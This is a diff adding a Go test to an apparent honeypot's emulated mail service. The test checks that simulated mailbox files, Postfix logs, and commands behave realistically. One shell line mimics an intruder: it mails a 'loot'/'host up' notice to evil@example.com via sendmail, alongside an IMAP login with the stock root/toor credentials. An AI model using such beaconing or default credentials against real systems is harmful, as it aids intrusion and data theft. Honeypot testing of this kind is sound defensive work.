@@ -1,6 +1,7 @@
 package mail
 
 import (
+	"bytes"
 	"context"
 	"crypto/hmac"
 	"crypto/md5"
@@ -15,13 +16,16 @@ import (
 	"strconv"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/the-it-dept/honeypot/internal/event"
 	"github.com/the-it-dept/honeypot/internal/quarantine"
 	"github.com/the-it-dept/honeypot/internal/services/net/wire"
 	"github.com/the-it-dept/honeypot/internal/services/net/wire/wiretest"
+	"github.com/the-it-dept/honeypot/internal/shell"
 	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/testkit"
+	"github.com/the-it-dept/honeypot/internal/world"
 )
 
 func b64(s string) string { return base64.StdEncoding.EncodeToString([]byte(s)) }
@@ -315,4 +319,45 @@ func FuzzIMAP(f *testing.F) {
 	in := "a LOGIN x y\r\na SELECT INBOX\r\n"
 	fuzz(f, NewIMAP, in+"a FETCH 1:* (FULL BODY[1]<1.2> BODY.PEEK[HEADER.FIELDS.NOT (TO)])\r\n", in+"a UID SEARCH UID 1:* SINCE 1-Jan-2026 HEADER To x\r\na UID STORE 1:* FLAGS \\Seen\r\na CLOSE\r\n", "a LOGIN {1}\r\nx {1+}\r\ny\r\na STATUS INBOX (MESSAGES UIDNEXT)\r\na APPEND INBOX {3+}\r\nabc\r\n", in+"a IDLE\r\nDONE\r\na LIST \"\" %\r\n",
 		in+"a CREATE a/b\r\na COPY 1:2 a/b\r\na MOVE 1 Trash\r\na RENAME a c\r\na RENAME INBOX d\r\na DELETE a/b\r\na UID EXPUNGE 1:*\r\na APPEND INBOX (\\Seen) {9+}\r\na: b\r\n\r\nc\r\na UID STORE 1:* -FLAGS.SILENT (\\Seen x)\r\n")
+}
+
+// What IMAP shows is on the machine: a file for each user, a log, a unit, and the programs that come with Postfix.
+func TestMailIsOnTheMachine(t *testing.T) {
+	t.Cleanup(world.Expose(world.Ports{TCP: map[uint16]string{22: "ssh", 25: "smtp", 143: "imap"}}))
+	d, mem, stop := testkit.Deps()
+	t.Cleanup(stop)
+	src := netip.MustParseAddrPort("127.0.0.1:40000")
+	sh := func(line string, want ...string) {
+		t.Helper()
+		var out bytes.Buffer
+		ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+		defer cancel()
+		shell.New(shell.Options{Deps: d, Sess: svc.NewSession(d.Bus, "ssh", src, 22), User: "root", Stdin: strings.NewReader(""), Stdout: &out, Stderr: &out}).Run(ctx, line)
+		for _, w := range want {
+			if !strings.Contains(out.String(), w) {
+				t.Errorf("%s: no %q in\n%s", line, w, out.String())
+			}
+		}
+	}
+	sh("grep -c '^From ' /var/mail/root; ls -l /var/mail/root; ls -l /var/log/mail.log", "3\n-rw------- 1 root mail ", "-rw-r----- 1 syslog adm 0 ")
+	c := wiretest.Dial(t, wiretest.With(t, NewSMTP, d), "smtp")
+	c.Send("EHLO bot\r\nMAIL FROM:<me@example.com>\r\nRCPT TO:<root@localhost>\r\nDATA\r\nSubject: here\r\n\r\nFrom me\r\n.\r\nQUIT\r\n")
+	c.All()
+	c.End()
+	sh("tail -4 /var/mail/root; cat /var/log/mail.log", "Subject: here\n\n>From me\n", "postfix/smtpd[", ": client=unknown[", "status=sent (delivered to mailbox)", ": removed\n")
+	i := wiretest.Dial(t, wiretest.With(t, NewIMAP, d), "imap")
+	i.Send("a LOGIN root toor\r\nb SELECT INBOX\r\nc STORE 1:3 +FLAGS (\\Deleted)\r\nd EXPUNGE\r\ne LOGOUT\r\n")
+	i.All()
+	i.End()
+	sh("grep -c '^From ' /var/mail/root; systemctl status postfix; systemctl is-active postfix postfix@-", "1\n", "Postfix Mail Transport Agent", "Active: active (exited)", "active\nactive\n")
+	sh("postconf mail_version myorigin; postconf -n | grep ^inet_i; postconf -e relayhost=x.example; postconf -h relayhost; mailq; postfix status", "mail_version = 3.8.6\nmyorigin = $myhostname\ninet_interfaces = all\nx.example\nMail queue is empty\n", "is running: PID: ")
+	sh("printf 'Subject: loot\\n\\nhost up\\n' | sendmail root evil@example.com; tail -5 /var/mail/root; grep -c pickup /var/log/mail.log", "Subject: loot\n\nhost up\n", "\n1\n")
+	stop()
+	seen := false
+	for _, e := range mem.Events() {
+		seen = seen || e.Data["tool"] == "sendmail" && e.Data["to"] == "root evil@example.com" && strings.Contains(e.Data["message"].(string), "host up")
+	}
+	if !seen {
+		t.Error("a message from the shell was not recorded")
+	}
 }
